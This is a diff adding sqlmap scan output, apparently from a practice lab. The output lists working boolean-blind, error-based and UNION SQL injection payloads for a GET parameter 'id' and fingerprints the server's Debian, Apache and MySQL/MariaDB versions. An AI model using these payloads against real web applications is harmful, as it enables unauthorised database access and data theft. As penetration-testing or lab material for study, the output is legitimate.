@@ -1,0 +1,18 @@
+sqlmap identified the following injection point(s) with a total of 171 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)
+    Payload: id=1' OR NOT 1248=1248#&Submit=Submit
+
+    Type: error-based
+    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)
+    Payload: id=1' AND EXTRACTVALUE(7763,CONCAT(0x5c,0x71766b7871,(SELECT (ELT(7763=7763,1))),0x717a787871))-- bGPP&Submit=Submit
+
+    Type: UNION query
+    Title: MySQL UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT CONCAT(0x71766b7871,0x4970714753615059664f734f63466850746d796a5a4e414b735650484e51644375484d4567455964,0x717a787871),NULL#&Submit=Submit
+---
+web server operating system: Linux Debian 9 (stretch)
+web application technology: Apache 2.4.25
+back-end DBMS: MySQL >= 5.1 (MariaDB fork)
